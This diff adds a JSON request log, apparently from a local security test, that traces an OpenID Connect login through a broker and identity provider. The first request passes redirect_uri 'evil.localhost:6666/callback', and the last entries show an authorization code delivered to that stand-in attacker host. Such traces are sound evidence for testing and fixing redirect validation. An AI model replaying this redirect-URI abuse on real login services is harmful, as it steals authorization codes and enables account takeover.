@@ -1,0 +1,44 @@
+[
+ {
+  "t": 1796044744.383098,
+  "metodo": "GET",
+  "url": "http://broker.localhost:8080/realms/portal/protocol/openid-connect/auth?client_id=cliente-teste&response_type=code&scope=openid&redirect_uri=http://evil.localhost:6666/callback&state=evil&code_challenge=o4ONSohPRB-M7B-jnKKtGBBp6pwKnYP_a_oIm-WdzLc&code_challenge_method=S256",
+  "status": 200,
+  "location": ""
+ },
+ {
+  "t": 1796044744.848253,
+  "metodo": "GET",
+  "url": "http://broker.localhost:8080/realms/portal/broker/univali/login?client_id=cliente-teste&tab_id=RNEE5anIj7c&client_data=eyJydSI6Imh0dHA6Ly9ldmlsLmxvY2FsaG9zdDo2NjY2L2NhbGxiYWNrIiwicnQiOiJjb2RlIiwic3QiOiJldmlsIn0&session_code=Qic5…",
+  "status": 303,
+  "location": "http://idp.localhost:8081/realms/univali/protocol/openid-connect/auth?scope=openid+profile+email&state=NNBeDZeYqr9fm36j_J8Y-GfmgC1BIPhqFcDLAP-KrzE.RNEE5anIj7c.c57KB_clSPGm959BgaSYLg.eyJydSI6Imh0dHA6Ly9ldmlsLmxvY2FsaG9zdDo2NjY2L2NhbGxiYWNrIiwicnQiOiJjb2RlIiwic3QiOiJldmlsIn0&response_type=code&client_id=portal-broker&redirect_uri=http%3A%2F%2Fbroker.localhost%3A8080%2Frealms%2Fportal%2Fbroker%2Funivali%2Fendpoint&code_challenge=Yih_8Om7Viuj-s55faRP0-gLUoi-SVrGe5tgWfH_AZU&code_challenge_method=S256&nonce=EOFnJ9fBCDyzuWdYRsBXVg"
+ },
+ {
+  "t": 1796044744.8533206,
+  "metodo": "GET",
+  "url": "http://idp.localhost:8081/realms/univali/protocol/openid-connect/auth?scope=openid+profile+email&state=NNBeDZeYqr9fm36j_J8Y-GfmgC1BIPhqFcDLAP-KrzE.RNEE5anIj7c.c57KB_clSPGm959BgaSYLg.eyJydSI6Imh0dHA6Ly9ldmlsLmxvY2FsaG9zdDo2NjY2L2NhbGxiYWNrIiwicnQiOiJjb2RlIiwic3QiOiJldmlsIn0&response_type=code&client_id=portal-broker&redirect_uri=http%3A%2F%2Fbroker.localhost%3A8080%2Frealms%2Fportal%2Fbroker%2Funivali%2Fendpoint&code_challenge=Yih_8Om7Viuj-s55faRP0-gLUoi-SVrGe5tgWfH_AZU&code_challenge_method=S256&nonce=EOFnJ9fBCDyzuWdYRsBXVg",
+  "status": 200,
+  "location": ""
+ },
+ {
+  "t": 1796044745.3446994,
+  "metodo": "POST",
+  "url": "http://idp.localhost:8081/realms/univali/login-actions/authenticate?session_code=XfBe…&execution=10ce55eb-286d-4868-8d11-93c35575a0a9&client_id=portal-broker&tab_id=mhE6OgXjVKs&client_data=eyJydSI6Imh0dHA6Ly9icm9rZXIubG9jYWxob3N0OjgwODAvcmVhbG1zL3BvcnRhbC9icm9rZXIvdW5pdmFsaS9lbmRwb2ludCIsInJ0IjoiY29kZSIsInN0IjoiTk5CZURaZVlxcjlmbTM2al9KOFktR2ZtZ0MxQklQaHFGY0RMQVAtS3J6RS5STkVFNWFuSWo3Yy5jNTdLQl9jbFNQR205NTlCZ2FTWUxnLmV5SnlkU0k2SW1oMGRIQTZMeTlsZG1sc0xteHZZMkZzYUc5emREbzJOalkyTDJOaGJHeGlZV05ySWl3aWNuUWlPaUpqYjJSbElpd2ljM1FpT2lKbGRtbHNJbjAifQ",
+  "status": 302,
+  "location": "http://broker.localhost:8080/realms/portal/broker/univali/endpoint?state=NNBeDZeYqr9fm36j_J8Y-GfmgC1BIPhqFcDLAP-KrzE.RNEE5anIj7c.c57KB_clSPGm959BgaSYLg.eyJydSI6Imh0dHA6Ly9ldmlsLmxvY2FsaG9zdDo2NjY2L2NhbGxiYWNrIiwicnQiOiJjb2RlIiwic3QiOiJldmlsIn0&session_state=L4ivHLjRLM8P20Ox4Y9w9nOr&iss=http%3A%2F%2Fidp.localhost%3A8081%2Frealms%2Funivali&code=f7b9…"
+ },
+ {
+  "t": 1796044745.421957,
+  "metodo": "GET",
+  "url": "http://broker.localhost:8080/realms/portal/broker/univali/endpoint?state=NNBeDZeYqr9fm36j_J8Y-GfmgC1BIPhqFcDLAP-KrzE.RNEE5anIj7c.c57KB_clSPGm959BgaSYLg.eyJydSI6Imh0dHA6Ly9ldmlsLmxvY2FsaG9zdDo2NjY2L2NhbGxiYWNrIiwicnQiOiJjb2RlIiwic3QiOiJldmlsIn0&session_state=L4ivHLjRLM8P20Ox4Y9w9nOr&iss=http%3A%2F%2Fidp.localhost%3A8081%2Frealms%2Funivali&code=f7b9…",
+  "status": 302,
+  "location": "http://evil.localhost:6666/callback?state=evil&session_state=754OKoYk13LPwIDbM-fnou3H&iss=http%3A%2F%2Fbroker.localhost%3A8080%2Frealms%2Fportal&code=a6f5…"
+ },
+ {
+  "t": 1796044745.449728,
+  "metodo": "GET",
+  "url": "http://evil.localhost:6666/callback?state=evil&session_state=754OKoYk13LPwIDbM-fnou3H&iss=http%3A%2F%2Fbroker.localhost%3A8080%2Frealms%2Fportal&code=a6f5…",
+  "status": null,
+  "location": ""
+ }
+]
